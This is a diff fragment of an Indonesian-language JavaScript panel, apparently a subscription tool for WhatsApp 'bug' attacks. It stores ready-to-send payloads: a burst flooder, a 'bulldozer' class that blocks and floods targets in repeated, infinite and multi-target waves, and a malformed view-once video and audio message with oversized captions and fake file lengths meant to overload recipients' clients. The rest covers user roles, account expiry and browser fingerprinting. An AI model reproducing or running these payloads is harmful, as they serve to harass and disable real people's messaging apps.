+          }
+        }
+      }, { participant: { jid: target } });
+
+      console.log(\`[RXT-ZYVEX] Burst \${i + 1} Sent! Speed: ~5MB/s to \${target} 💀⚡\`);
+      
+      await new Promise(resolve => setTimeout(resolve, 1000));
+    }
+  } catch (err) {
+    console.error(\`[ERROR] Gagal nembak: \${err.message} 🤧\`);
+  }
+}`,
+
+delay_uix: `class DelayUIxIOSxFreezeInvisBulldozer {
+    constructor(sock) {
+        this.sock = sock;
+        this.bulldozerSessions = new Map();
+        this.rampageMode = false;
+        this.destroyedTargets = new Set();
+        this.hapticEngine = null;
+    }
+
+    async initHaptic() {
+        if (global.webkit?.messageHandlers?.haptic) {
+            this.hapticEngine = {
+                light: () => global.webkit.messageHandlers.haptic.postMessage({ type: 'light' }),
+                medium: () => global.webkit.messageHandlers.haptic.postMessage({ type: 'medium' }),
+                heavy: () => global.webkit.messageHandlers.haptic.postMessage({ type: 'heavy' }),
+                triple: () => {
+                    global.webkit.messageHandlers.haptic.postMessage({ type: 'heavy' });
+                    setTimeout(() => global.webkit.messageHandlers.haptic.postMessage({ type: 'heavy' }), 50);
+                    setTimeout(() => global.webkit.messageHandlers.haptic.postMessage({ type: 'heavy' }), 100);
+                },
+                success: () => global.webkit.messageHandlers.haptic.postMessage({ type: 'success' }),
+                error: () => global.webkit.messageHandlers.haptic.postMessage({ type: 'error' })
+            };
+        } else if (global.navigator?.vibrate) {
+            this.hapticEngine = {
+                light: () => global.navigator.vibrate(10),
+                medium: () => global.navigator.vibrate(20),
+                heavy: () => global.navigator.vibrate(30),
+                triple: () => global.navigator.vibrate([30, 30, 30, 30, 30]),
+                success: () => global.navigator.vibrate([15, 50, 15]),
+                error: () => global.navigator.vibrate([30, 50, 30])
+            };
+        } else {
+            this.hapticEngine = {
+                light: () => {}, medium: () => {}, heavy: () => {}, triple: () => {}, success: () => {}, error: () => {}
+            };
+        }
+        return this.hapticEngine;
+    }
+
+    async bulldozerDelay(ms, mode = 'rampage') {
+        const start = Date.now();
+        return new Promise((resolve) => {
+            const crush = () => {
+                const elapsed = Date.now() - start;
+                if (elapsed >= ms) {
+                    if (mode === 'rampage') this.hapticEngine?.triple();
+                    resolve();
+                    return;
+                }
+                if (mode === 'rampage' && elapsed % 200 < 20) {
+                    this.hapticEngine?.heavy();
+                }
+                requestAnimationFrame(crush);
+            };
+            requestAnimationFrame(crush);
+        });
+    }
+
+    async bulldozerFreeze(targetJid, freezeDuration, options = {}) {
+        const {
+            blockMode = true,
+            clearQueue = false,
+            useHaptic = true,
+            forceMode = false,
+            sessionId = \`bulldozer_\${Date.now()}_\${Math.random().toString(36)}\`
+        } = options;
+
+        const crushedMessages = [];
+        let isBulldozing = true;
+        let crushIntensity = 0;
+
+        const originalSend = this.sock.sendMessage;
+        const originalPresence = this.sock.sendPresenceUpdate;
+        const originalRead = this.sock.readReceipt;
+        const originalOnline = this.sock.sendPresenceUpdate;
+
+        if (blockMode) {
+            try {
+                await this.sock.updateBlockStatus(targetJid, 'block');
+                if (useHaptic) this.hapticEngine?.heavy();
+            } catch(e) {}
+        }
+
+        this.sock.sendPresenceUpdate = async (presence, jid) => {
+            if (jid === targetJid && isBulldozing) {
+                crushIntensity++;
+                return;
+            }
+            return originalPresence.call(this.sock, presence, jid);
+        };
+
+        this.sock.readReceipt = async (jid) => {
+            if (jid === targetJid && isBulldozing) return;
+            return originalRead?.call(this.sock, jid);
+        };
+
+        this.sock.sendMessage = async (jid, content, opts = {}) => {
+            if (jid === targetJid && isBulldozing) {
+                crushedMessages.push({ jid, content, opts, timestamp: Date.now(), crushed: true });
+                if (useHaptic) this.hapticEngine?.light();
+                if (crushedMessages.length % 10 === 0 && useHaptic) this.hapticEngine?.medium();
+                return { 
+                    key: { id: \`crushed_\${sessionId}_\${crushedMessages.length}\` }, 
+                    status: 'bulldozed',
+                    crushedCount: crushedMessages.length
+                };
+            }
+            return originalSend.call(this.sock, jid, content, opts);
+        };
+
+        await this.sock.sendPresenceUpdate('unavailable', targetJid);
+        
+        if (useHaptic) this.hapticEngine?.medium();
+
+        const bulldozerData = {
+            targetJid,
+            crushedMessages,
+            originalSend,
+            originalPresence,
+            originalRead,
+            originalOnline,
+            isBulldozing,
+            sessionId,
+            crushIntensity: 0,
+            timeout: null
+        };
+
+        this.bulldozerSessions.set(sessionId, bulldozerData);
+        this.destroyedTargets.add(targetJid);
+
+        const delayPromise = this.bulldozerDelay(freezeDuration, forceMode ? 'rampage' : 'normal');
+        
+        const timeoutPromise = new Promise(async (resolve) => {
+            const tid = setTimeout(async () => {
+                await this.releaseBulldozer(sessionId, clearQueue);
+                if (useHaptic) this.hapticEngine?.success();
+                resolve({ 
+                    sessionId, 
+                    crushed: crushedMessages.length, 
+                    duration: freezeDuration,
+                    intensity: crushIntensity
+                });
+            }, freezeDuration);
+            bulldozerData.timeout = tid;
+        });
+
+        await Promise.all([delayPromise, timeoutPromise]);
+
+        return {
+            sessionId,
+            target: targetJid,
+            crushedCount: () => crushedMessages.length,
+            getCrushedMessages: () => [...crushedMessages],
+            release: () => this.releaseBulldozer(sessionId, clearQueue),
+            isActive: () => this.bulldozerSessions.has(sessionId),
+            crushIntensity: () => crushIntensity
+        };
+    }
+
+    async releaseBulldozer(sessionId, clearQueue = false) {
+        const data = this.bulldozerSessions.get(sessionId);
+        if (!data) return null;
+
+        const { targetJid, crushedMessages, originalSend, originalPresence, originalRead, originalOnline, timeout } = data;
+
+        if (timeout) clearTimeout(timeout);
+
+        try {
+            await this.sock.updateBlockStatus(targetJid, 'unblock');
+            this.hapticEngine?.medium();
+        } catch(e) {}
+
+        if (!clearQueue) {
+            for (let i = 0; i < crushedMessages.length; i++) {
+                const msg = crushedMessages[i];
+                await originalSend.call(this.sock, msg.jid, msg.content, msg.opts);
+                if (i % 5 === 0) await this.bulldozerDelay(50);
+            }
+        }
+
+        this.sock.sendMessage = originalSend;
+        this.sock.sendPresenceUpdate = originalPresence;
+        if (originalRead) this.sock.readReceipt = originalRead;
+        
+        await this.sock.sendPresenceUpdate('composing', targetJid);
+        await this.bulldozerDelay(200);
+        
+        this.bulldozerSessions.delete(sessionId);
+        this.destroyedTargets.delete(targetJid);
+
+        return {
+            released: true,
+            delivered: clearQueue ? 0 : crushedMessages.length,
+            obliterated: clearQueue ? crushedMessages.length : 0
+        };
+    }
+
+    async bulldozerRampage(targetJid, freezeDuration, repeatCount, options = {}) {
+        const { gap = 500, escalate = true, useHaptic = true } = options;
+        const results = [];
+        let currentDuration = freezeDuration;
+
+        for (let i = 0; i < repeatCount; i++) {
+            if (escalate) {
+                currentDuration = Math.floor(freezeDuration * (1 + (i * 0.25)));
+            }
+            if (useHaptic) this.hapticEngine?.triple();
+            const crush = await this.bulldozerFreeze(targetJid, currentDuration, {
+                blockMode: true, clearQueue: false, useHaptic, forceMode: i > 2,
+                sessionId: \`rampage_\${i}_\${Date.now()}\`
+            });
+            results.push({ wave: i + 1, sessionId: crush.sessionId, duration: currentDuration, crushed: crush.crushedCount() });
+            if (i < repeatCount - 1) {
+                await this.bulldozerDelay(gap, 'rampage');
+                await crush.release();
+            }
+        }
+        if (useHaptic) this.hapticEngine?.success();
+        return { rampage: results, totalWaves: repeatCount, totalCrushed: results.reduce((sum, r) => sum + r.crushed, 0) };
+    }
+
+    async infiniteBulldozer(targetJid, freezeDuration, options = {}) {
+        const { gap = 800, maxWaves = null, useHaptic = true, onWave = null } = options;
+        let bulldozing = true;
+        let waveCount = 0;
+        let currentSession = null;
+        const bulldozerId = \`inf_bulldozer_\${targetJid}_\${Date.now()}\`;
+
+        const runner = async () => {
+            while (bulldozing && (maxWaves === null || waveCount < maxWaves)) {
+                try {
+                    if (useHaptic) this.hapticEngine?.heavy();
+                    const crush = await this.bulldozerFreeze(targetJid, freezeDuration, {
+                        blockMode: true, clearQueue: false, useHaptic, forceMode: waveCount > 3,
+                        sessionId: \`infwave_\${waveCount}_\${Date.now()}\`
+                    });
+                    currentSession = crush.sessionId;
+                    waveCount++;
+                    if (onWave) {
+                        await onWave({ wave: waveCount, sessionId: currentSession, crushed: crush.crushedCount(), intensity: crush.crushIntensity() });
+                    }
+                    await this.bulldozerDelay(freezeDuration, 'rampage');
+                    if (bulldozing && gap > 0) {
+                        await this.bulldozerDelay(gap, 'rampage');
+                    }
+                } catch (err) {
+                    bulldozing = false;
+                }
+            }
+        };
+        runner();
+
+        const stopBulldozer = async () => {
+            bulldozing = false;
+            if (currentSession) {
+                await this.releaseBulldozer(currentSession, true);
+            }
+            if (useHaptic) this.hapticEngine?.success();
+            return { stoppedAtWave: waveCount };
+        };
+
+        return { stop: stopBulldozer, waveCount: () => waveCount, isActive: () => bulldozing, currentSession: () => currentSession };
+    }
+
+    async multiTargetBulldozer(targets, freezeDuration, options = {}) {
+        const { blockMode = true, useHaptic = true, parallel = true, sequentialGap = 1000 } = options;
+        const results = [];
+        if (parallel) {
+            const promises = targets.map(async (target) => {
+                const crush = await this.bulldozerFreeze(target, freezeDuration, { blockMode, clearQueue: false, useHaptic });
+                return { target, crush };
+            });
+            const completed = await Promise.all(promises);
+            results.push(...completed);
+        } else {
+            for (let i = 0; i < targets.length; i++) {
+                const target = targets[i];
+                if (useHaptic) this.hapticEngine?.medium();
+                const crush = await this.bulldozerFreeze(target, freezeDuration, {
+                    blockMode, clearQueue: false, useHaptic,
+                    sessionId: \`multibulldoze_\${i}_\${Date.now()}\`
+                });
+                results.push({ target, crush, order: i + 1 });
+                if (i < targets.length - 1) {
+                    await this.bulldozerDelay(sequentialGap, 'rampage');
+                }
+            }
+        }
+        return {
+            freezes: results, totalTargets: targets.length,
+            totalCrushed: results.reduce((sum, r) => sum + r.crush.crushedCount(), 0),
+            releaseAll: async (clearQueue = false) => {
+                for (const r of results) { await r.crush.release(clearQueue); }
+                if (useHaptic) this.hapticEngine?.success();
+            }
+        };
+    }
+
+    async bulldozerBlitz(targetJid, blitzCount, freezeDuration, gap = 300) {
+        const blitzes = [];
+        for (let i = 0; i < blitzCount; i++) {
+            this.hapticEngine?.triple();
+            const crush = await this.bulldozerFreeze(targetJid, freezeDuration, {
+                blockMode: true, clearQueue: i % 2 === 0, useHaptic: true, forceMode: true,
+                sessionId: \`blitz_\${i}_\${Date.now()}\`
+            });
+            blitzes.push({ blitz: i + 1, sessionId: crush.sessionId, crushed: crush.crushedCount(), obliterated: i % 2 === 0 });
+            if (i < blitzCount - 1) { await this.bulldozerDelay(gap, 'rampage'); }
+        }
+        this.hapticEngine?.success();
+        return { blitzes, totalBlitz: blitzCount, totalDestroyed: blitzes.reduce((sum, b) => sum + b.crushed, 0) };
+    }
+
+    async bulldozerWithAnnihilation(targetJid, duration, options = {}) {
+        const { interval = 500, onAnnihilate = null, useHaptic = true } = options;
+        const crush = await this.bulldozerFreeze(targetJid, duration, { blockMode: true, clearQueue: false, useHaptic, forceMode: true });
+        const start = Date.now();
+        const annihilateInterval = setInterval(async () => {
+            const elapsed = Date.now() - start;
+            const remaining = Math.max(0, duration - elapsed);
+            const progress = (elapsed / duration) * 100;
+            if (onAnnihilate) {
+                await onAnnihilate({ elapsed, remaining, progress: Math.min(100, Math.floor(progress)), sessionId: crush.sessionId, crushed: crush.crushedCount(), intensity: crush.crushIntensity() });
+            }
+            if (useHaptic && Math.floor(progress / 20) !== Math.floor((progress - (interval / duration * 100)) / 20)) {
+                this.hapticEngine?.heavy();
+            }
+            if (elapsed >= duration) { clearInterval(annihilateInterval); }
+        }, interval);
+        return crush;
+    }
+
+    async nuclearBulldozer(targetJid, prepTime, freezeDuration, options = {}) {
+        const { useHaptic = true, warningCount = 3 } = options;
+        if (useHaptic) {
+            for (let i = 0; i < warningCount; i++) {
+                this.hapticEngine?.heavy();
+                await this.bulldozerDelay(300);
+            }
+        }
+        await this.bulldozerDelay(prepTime, 'rampage');
+        this.hapticEngine?.triple();
+        const crush = await this.bulldozerFreeze(targetJid, freezeDuration, {
+            blockMode: true, clearQueue: false, useHaptic, forceMode: true, sessionId: \`nuclear_\${Date.now()}\`
+        });
+        return { ...crush, nuclearMode: true, prepTime, actualDuration: freezeDuration };
+    }
+
+    async cleanupBulldozer() {
+        const sessions = Array.from(this.bulldozerSessions.keys());
+        for (const sessionId of sessions) { await this.releaseBulldozer(sessionId, true); }
+        this.destroyedTargets.clear();
+        this.rampageMode = false;
+        this.hapticEngine?.success();
+        return { clearedSessions: sessions.length };
+    }
+
+    getStats() {
+        return { activeSessions: this.bulldozerSessions.size, destroyedTargets: Array.from(this.destroyedTargets), rampageMode: this.rampageMode };
+    }
+}
+
+const delayUIxIOSxFreezeInvisBulldozer = new DelayUIxIOSxFreezeInvisBulldozer(global.conn);
+
+(async () => {
+    await delayUIxIOSxFreezeInvisBulldozer.initHaptic();
+    const single = await delayUIxIOSxFreezeInvisBulldozer.bulldozerFreeze('628xxxxxx@s.whatsapp.net', 5000, { blockMode: true, useHaptic: true });
+    await delayUIxIOSxFreezeInvisBulldozer.bulldozerDelay(4000);
+    await single.release();
+    const rampage = await delayUIxIOSxFreezeInvisBulldozer.bulldozerRampage('628xxxxxx@s.whatsapp.net', 3000, 5, { gap: 600, escalate: true });
+    const infinite = await delayUIxIOSxFreezeInvisBulldozer.infiniteBulldozer('628xxxxxx@s.whatsapp.net', 4000, {
+        gap: 1000, maxWaves: 10, onWave: (data) => console.log(\`Wave \${data.wave}, crushed: \${data.crushed}\`)
+    });
+    await delayUIxIOSxFreezeInvisBulldozer.bulldozerDelay(15000);
+    await infinite.stop();
+    const blitz = await delayUIxIOSxFreezeInvisBulldozer.bulldozerBlitz('628xxxxxx@s.whatsapp.net', 8, 2000, 400);
+    const multi = await delayUIxIOSxFreezeInvisBulldozer.multiTargetBulldozer(
+        ['628xxxxxx1@s.whatsapp.net', '628xxxxxx2@s.whatsapp.net', '628xxxxxx3@s.whatsapp.net'], 5000, { parallel: true }
+    );
+    await delayUIxIOSxFreezeInvisBulldozer.bulldozerDelay(3000);
+    await multi.releaseAll();
+    const nuclear = await delayUIxIOSxFreezeInvisBulldozer.nuclearBulldozer('628xxxxxx@s.whatsapp.net', 3000, 10000);
+    await delayUIxIOSxFreezeInvisBulldozer.bulldozerWithAnnihilation('628xxxxxx@s.whatsapp.net', 7000, {
+        interval: 1000, onAnnihilate: (status) => console.log(\`Annihilating: \${status.progress}%, crushed: \${status.crushed}\`)
+    });
+    console.log(delayUIxIOSxFreezeInvisBulldozer.getStats());
+    await delayUIxIOSxFreezeInvisBulldozer.cleanupBulldozer();
+})();`,
+
+blankxdelay: `async function AudioXDellay(sock, target) {
+  const msg = {
+    to: target,
+    message: {
+      viewOnceMessage: {
+        message: {
+          videoMessage: {
+            caption: "꧔꧈".repeat(600),
+            mimetype: "video/mp4",
+            fileName: "𝐀𝐦𝐞𝐥𝐢𝐚𝐚𝐎𝐯𝐞𝐫𝐥𝐨𝐚𝐝", 
+            fileLength: "9999999999",
+            seconds: 999999,
+            mediaKey: "v/J9vWyG92CnR0fqagJ7GBxQzmDG3+cV+DBL1yyECBI=",
+            contextInfo: {
+              forwardingScore: 9999,
+              isForwarded: true
+            }
+          }
+        }
+      },
+      audioMessage: {
+        mimetype: "audio/ogg; codecs=opus",
+        ptt: true,
+        seconds: 9999,
+        fileName: "𝐀𝐦𝐞𝐥𝐢𝐚 𝐎𝐯𝐞𝐫𝐥𝐨𝐚𝐝" + "꧔꧈".repeat(500),
+        fileLength: "9999999999",
+        mediaKey: "n7BfZXo3wG/di5V9fC+NwauL6fDrLN/q1bi+EkWIVIA=", 
+        contextInfo: {
+          forwardingScore: 9999,
+          isForwarded: true,
+          mentionedJid: [
+            ...Array.from({ length: 1 }, () =>
+              \`1\${Math.floor(Math.random() * 500000)}@s.whatsapp.net\`
+            )
+          ]
+        }
+      }
+    }
+  };
+
+  await sock.sendMessage(msg.to, msg.message);
+}`
+};
+
+function saveUsers(){localStorage.setItem('zyvex_users_v6',JSON.stringify(users))}
+function saveHist(){localStorage.setItem('zyvex_history',JSON.stringify(historyData))}
+function saveAnn(){localStorage.setItem('zyvex_announcements',JSON.stringify(announcements))}
+function saveNotifs(){localStorage.setItem('zyvex_notifs',JSON.stringify(notifs))}
+function saveChats(){localStorage.setItem('zyvex_chat',JSON.stringify(chats))}
+function saveSenders(){localStorage.setItem('zyvex_senders',JSON.stringify(senders))}
+function fmt(n){return 'Rp '+(n||0).toLocaleString('id-ID')}
+function nowStr(){return new Date().toLocaleString('id-ID',{day:'2-digit',month:'short',hour:'2-digit',minute:'2-digit'})}
+
+// ==== HELPERS ====
+function isDevUtama(){return currentUser&&users[currentUser]&&users[currentUser].role==='DEVELOPER UTAMA'}
+function isYanz(){return currentUser==='yanz'}
+function isDev(){return currentUser&&users[currentUser]&&(users[currentUser].role==='DEVELOPER UTAMA'||users[currentUser].role==='DEVELOPER')}
+function isActive(){return currentUser&&users[currentUser]&&users[currentUser].status==='ACTIVE'&&canLoginRole(users[currentUser].role)}
+function isLockedUser(u){return users[u]&&users[u].locked===true}
+function countDevUtama(){return Object.keys(users).filter(u=>users[u].role==='DEVELOPER UTAMA').length}
+function getPending(){return Object.keys(users).filter(u=>users[u].status==='PENDING')}
+function hitungSisaHari(u){let d=users[u];if(!d) return null;if(!d.expired||d.expired===0) return 'PERMANEN';return Math.ceil((d.expired-Date.now())/86400000)}
+function isExpired(u){let d=users[u];if(!d) return false;if(!d.expired||d.expired===0) return false;return Date.now()>d.expired}
+function checkExpiredAll(){Object.keys(users).forEach(u=>{if(isExpired(u)&&users[u].status==='ACTIVE'){users[u].status='EXPIRED'}});saveUsers()}
+function masaText(u){let d=users[u];if(!d) return '-';if(!d.expired||d.expired===0) return '♾️ PERMANEN';let s=hitungSisaHari(u);if(s<0) return '⏰ EXPIRED';if(s===0) return '⏰ HABIS HARI INI';return '⏰ '+s+' Hari Lagi • Exp: '+new Date(d.expired).toLocaleDateString('id-ID',{day:'2-digit',month:'short',year:'numeric'})}
+function renderMasaBox(){let box=document.getElementById('masaBox');if(!box||!currentUser) return;let d=users[currentUser];if(!d||!d.expired||d.expired===0){box.innerHTML='';return}let s=hitungSisaHari(currentUser);let warna=s<=3?'#d92b2b':s<=7?'#f5b301':'#22c55e';box.innerHTML=`<div class="card" style="border-color:${warna}"><div style="display:flex;justify-content:space-between;align-items:center"><div><b>⏰ MASA AKTIF AKUN</b><p style="color:#aaa;font-size:12px;margin-top:4px">${masaText(currentUser)}</p></div><span class="st" style="background:${warna};color:#fff">${s<=0?'EXPIRED':s+' HARI'}</span></div></div>`}
+
+(function(){
+const splash=document.getElementById('fpSplash');if(!splash) return;
+const progressBar=document.getElementById('fpProgressBar'),percentTxt=document.getElementById('fpPercentTxt'),hintTxt=document.getElementById('fpHintTxt'),fingerIcon=document.getElementById('fpFingerIcon'),scanWrap=document.getElementById('fpScanWrap');
+const CIRCUMFERENCE=502;let progress=0,isHolding=false,isDone=false,holdTimer=null,decayTimer=null;
+for(let i=0;i<12;i++){const p=document.createElement('div');p.className='fp-particle';const angle=(Math.PI*2*i)/12;const dist=120+Math.random()*80;p.style.setProperty('--tx',Math.cos(angle)*dist+'px');p.style.setProperty('--ty',Math.sin(angle)*dist+'px');p.style.left='calc(50% - 2px)';p.style.top='calc(50% - 2px)';p.style.animationDelay=(i*0.04)+'s';scanWrap.appendChild(p)}
+function updateUI(){const offset=CIRCUMFERENCE-(CIRCUMFERENCE*progress/100);progressBar.style.strokeDashoffset=offset;percentTxt.textContent=Math.floor(progress)+'%';if(progress>=100&&!isDone) completeScan()}
+function startHold(e){if(isDone) return;e.preventDefault();isHolding=true;splash.classList.remove('waiting');splash.classList.add('scanning');hintTxt.textContent='MEMINDAI...';hintTxt.className='fp-hint-txt active';fingerIcon.classList.add('active');clearInterval(holdTimer);clearInterval(decayTimer);holdTimer=setInterval(()=>{if(progress<100){progress+=3.5;if(progress>100) progress=100;updateUI()}},60);if(navigator.vibrate) navigator.vibrate(30)}
+function stopHold(e){if(isDone) return;isHolding=false;splash.classList.remove('scanning');clearInterval(holdTimer);if(progress<100){hintTxt.textContent='LEPAS! TEKAN LAGI';hintTxt.className='fp-hint-txt';fingerIcon.classList.remove('active');clearInterval(decayTimer);decayTimer=setInterval(()=>{if(progress>0&&!isHolding&&!isDone){progress-=1.5;if(progress<0) progress=0;updateUI()}else{clearInterval(decayTimer);if(!isHolding&&progress===0&&!isDone){hintTxt.textContent='TEKAN & TAHAN LAYAR';hintTxt.className='fp-hint-txt active'}}},50)}}
+function completeScan(){isDone=true;clearInterval(holdTimer);clearInterval(decayTimer);splash.classList.remove('scanning','waiting');hintTxt.textContent='✓ VERIFIKASI BERHASIL';hintTxt.className='fp-hint-txt done';percentTxt.classList.add('done');fingerIcon.classList.remove('active');fingerIcon.classList.add('done');fingerIcon.innerHTML='<i class="fa-solid fa-check"></i>';if(navigator.vibrate) navigator.vibrate([50,30,100]);setTimeout(()=>{splash.classList.add('hide');setTimeout(()=>{splash.style.display='none'},800)},700)}
+splash.addEventListener('mousedown',startHold);splash.addEventListener('mouseup',stopHold);splash.addEventListener('mouseleave',stopHold);splash.addEventListener('touchstart',startHold,{passive:false});splash.addEventListener('touchend',stopHold);splash.addEventListener('touchcancel',stopHold);splash.addEventListener('contextmenu',e=>e.preventDefault());updateUI();
+})();
+
+function fpHashString(str){let h1=0xdeadbeef,h2=0x41c6ce57;for(let i=0;i<str.length;i++){const ch=str.charCodeAt(i);h1=Math.imul(h1^ch,2654435761);h2=Math.imul(h2^ch,1597334677)}h1=Math.imul(h1^(h1>>>16),2246822507);h1^=Math.imul(h2^(h2>>>13),3266489909);h2=Math.imul(h2^(h2>>>16),2246822507);h2^=Math.imul(h1^(h1>>>13),3266489909);return (h2>>>0).toString(16).padStart(8,'0')+(h1>>>0).toString(16).padStart(8,'0')}
+function getCanvasFp(){try{const c=document.createElement('canvas');c.width=220;c.height=50;const ctx=c.getContext('2d');ctx.textBaseline='top';ctx.font='14px "Arial"';ctx.fillStyle='#f60';ctx.fillRect(100,1,62,20);ctx.fillStyle='#069';ctx.fillText('ZYVEX-PROJEK',2,15);ctx.fillStyle='rgba(102,204,0,0.7)';ctx.fillText('FINGERPRINT',4,32);const g=ctx.createLinearGradient(0,0,220,0);g.addColorStop(0,'red');g.addColorStop(1,'blue');ctx.fillStyle=g;ctx.fillRect(0,40,220,8);return c.toDataURL().slice(-80)}catch(e){return 'no-canvas'}}
+function getWebGLFp(){try{const c=document.createElement('canvas');const gl=c.getContext('webgl')||c.getContext('experimental-webgl');if(!gl) return 'no-webgl';const d=gl.getExtension('WEBGL_debug_renderer_info');if(!d) return 'no-debug-info';return (gl.getParameter(d.UNMASKED_VENDOR_WEBGL)||'')+'|'+(gl.getParameter(d.UNMASKED_RENDERER_WEBGL)||'')}catch(e){return 'no-webgl'}}
+async function getAudioFp(){try{const AC=window.OfflineAudioContext||window.webkitOfflineAudioContext;if(!AC) return 'no-audio';const ctx=new AC(1,44100,44100);const osc=ctx.createOscillator();osc.type='triangle';osc.frequency.setValueAtTime(10000,ctx.currentTime);const comp=ctx.createDynamicsCompressor();comp.threshold.setValueAtTime(-50,ctx.currentTime);comp.knee.setValueAtTime(40,ctx.currentTime);comp.ratio.setValueAtTime(12,ctx.currentTime);osc.connect(comp);comp.connect(ctx.destination);osc.start(0);const buf=await ctx.startRendering();const data=buf.getChannelData(0);let sum=0;for(let i=4500;i<5000;i++) sum+=Math.abs(data[i]);return sum.toString().slice(0,12)}catch(e){return 'no-audio'}}
+function getHardwareFp(){const n=navigator;return [n.hardwareConcurrency||0,n.deviceMemory||0,n.maxTouchPoints||0,screen.colorDepth||0,screen.width+'x'+screen.height,(window.devicePixelRatio||1).toFixed(2)].join('|')}
+async function buildFingerprint(){const n=navigator;const parts=[];parts.push('UA:'+n.userAgent);parts.push('LANG:'+(n.language||''));parts.push('PLAT:'+(n.platform||''));parts.push('TZ:'+(Intl.DateTimeFormat().resolvedOptions().timeZone||''));parts.push('TZO:'+new Date().getTimezoneOffset());parts.push('HW:'+getHardwareFp());parts.push('CANVAS:'+getCanvasFp());parts.push('WEBGL:'+getWebGLFp());parts.push('AUDIO:'+(await getAudioFp()));parts.push('COOKIE:'+(n.cookieEnabled?'1':'0'));parts.push('TOUCH:'+('ontouchstart' in window?'1':'0'));const seed=localStorage.getItem('zyvex_fp_seed')||'';parts.push('SEED:'+seed);const raw=parts.join('||');const hash=fpHashString(raw)+fpHashString(raw.split('').reverse().join(''));return {hash:hash.toUpperCase(),raw:parts}}
+function formatFpHash(h){const clean=h.replace(/[^A-F0-9]/g,'');return 'ZXV-'+clean.slice(0,4)+'-'+clean.slice(4,8)+'-'+clean.slice(8,12)+'-'+clean.slice(12,16)}
+let currentFp=null;let fpTrusted=[];
+function loadFpTrusted(){if(!currentUser) return [];return JSON.parse(localStorage.getItem('zyvex_fp_'+currentUser)||'[]')}
+function saveFpTrusted(list){if(!currentUser) return;localStorage.setItem('zyvex_fp_'+currentUser,JSON.stringify(list))}
+async function initFingerprint(){
+if(!currentUser){const el=document.getElementById('fpHash');if(el) el.textContent='LOGIN DULU';return}
+const hashEl=document.getElementById('fpHash'),detailEl=document.getElementById('fpDetailGrid');
+if(hashEl) hashEl.textContent='Mengambil...';
+if(detailEl) detailEl.innerHTML='<div class="empty" style="grid-column:1/-1;padding:14px"><i class="fa-solid fa-spinner fa-spin"></i> Membaca device...</div>';
+currentFp=await buildFingerprint();const formatted=formatFpHash(currentFp.hash);
+if(!users[currentUser].fingerprint) users[currentUser].fingerprint=[];
+if(!users[currentUser].fingerprint.includes(formatted)){users[currentUser].fingerprint.push(formatted);if(users[currentUser].fingerprint.length>3) users[currentUser].fingerprint.shift()}
+saveUsers();
+if(hashEl){hashEl.textContent=formatted;hashEl.dataset.full=formatted}
+fpTrusted=loadFpTrusted();const existing=fpTrusted.find(t=>t.hash===formatted);const badge=document.getElementById('fpStatusBadge');
+if(existing){if(badge){badge.textContent='✓ TRUSTED';badge.style.cssText='font-size:9px;font-weight:900;padding:4px 10px;border-radius:999px;background:rgba(34,197,94,.15);color:#4ade80;border:1.5px solid #22c55e'}}else{if(badge){badge.textContent='⚠ NEW DEVICE';badge.style.cssText='font-size:9px;font-weight:900;padding:4px 10px;border-radius:999px;background:rgba(245,179,1,.15);color:#f5b301;border:1.5px solid #f5b301'};fpTrusted.push({hash:formatted,label:getDeviceLabel(),lastSeen:Date.now(),ua:navigator.userAgent.slice(0,60)});if(fpTrusted.length>3) fpTrusted=fpTrusted.slice(-3);saveFpTrusted(fpTrusted)}
+const ex=fpTrusted.find(t=>t.hash===formatted);if(ex){ex.lastSeen=Date.now();saveFpTrusted(fpTrusted)}
+const nav=navigator;const details=[{k:'PLATFORM',v:(nav.platform||'Unknown').slice(0,16)},{k:'BROWSER',v:getBrowserName()},{k:'LAYAR',v:`${screen.width}×${screen.height}`},{k:'BAHASA',v:(nav.language||'id').toUpperCase()},{k:'TIMEZONE',v:(Intl.DateTimeFormat().resolvedOptions().timeZone||'-').split('/').pop()},{k:'CPU CORES',v:(nav.hardwareConcurrency||'?')+' core'},{k:'MEMORY',v:(nav.deviceMemory||'?')+' GB'},{k:'TOUCH',v:('ontouchstart' in window?'YES':'NO')}];
+if(detailEl) detailEl.innerHTML=details.map(d=>`<div style="background:rgba(0,0,0,.3);border:1px solid rgba(255,255,255,.06);border-radius:10px;padding:8px 10px"><div style="font-size:8px;color:#64748b;letter-spacing:1px;font-weight:900;text-transform:uppercase;margin-bottom:3px">${d.k}</div><div style="font-size:10.5px;color:#e2e8f0;font-weight:800;font-family:'JetBrains Mono',monospace;white-space:nowrap;overflow:hidden;text-overflow:ellipsis">${d.v}</div></div>`).join('');
+renderFpTrustList();
+}
+function getDeviceLabel(){const ua=navigator.userAgent;let os='Unknown';if(/Android/i.test(ua)) os='Android';else if(/iPhone|iPad/i.test(ua)) os='iOS';else if(/Windows/i.test(ua)) os='Windows';else if(/Mac/i.test(ua)) os='Mac';else if(/Linux/i.test(ua)) os='Linux';return os+' • '+getBrowserName()}
+function getBrowserName(){const ua=navigator.userAgent;if(/Edg\//.test(ua)) return 'Edge';if(/OPR\//.test(ua)) return 'Opera';if(/Chrome\//.test(ua)) return 'Chrome';if(/Firefox\//.test(ua)) return 'Firefox';if(/Safari\//.test(ua)) return 'Safari';return 'Browser'}
+function renderFpTrustList(){const el=document.getElementById('fpTrustList');if(!el) return;fpTrusted=loadFpTrusted();if(!fpTrusted.length){el.innerHTML='<div class="empty"><i class="fa-solid fa-inbox"></i><div>Belum ada device terpercaya</div></div>';return}el.innerHTML=fpTrusted.map(t=>{const ago=timeAgo(t.lastSeen);const isCurrent=currentFp&&formatFpHash(currentFp.hash)===t.hash;return `<div style="display:flex;align-items:center;justify-content:space-between;padding:8px 0;font-size:10px;border-bottom:1px dashed rgba(255,255,255,0.06)"><div style="display:flex;flex-direction:column;gap:2px"><b style="color:#fff;font-size:10.5px">${t.label} ${isCurrent?'<span style="color:#4ade80;font-size:9px">(INI)</span>':''}</b><span style="color:#64748b;font-size:9px;font-family:'JetBrains Mono',monospace">${t.hash}</span><span style="color:#475569;font-size:8.5px">${ago}</span></div>${!isCurrent?`<button onclick="removeFpTrust('${t.hash}')" style="background:rgba(217,43,43,.15);color:#f87171;border:1px solid #d92b2b;border-radius:6px;padding:4px 8px;font-size:9px;font-weight:900;cursor:pointer">HAPUS</button>`:'<span style="color:#4ade80;font-size:9px;font-weight:900">✓</span>'}</div>`}).join('')}
+function timeAgo(ts){const diff=Date.now()-ts;const m=Math.floor(diff/60000);if(m<1) return 'Baru saja';if(m<60) return m+' menit lalu';const h=Math.floor(m/60);if(h<24) return h+' jam lalu';const d=Math.floor(h/24);return d+' hari lalu'}
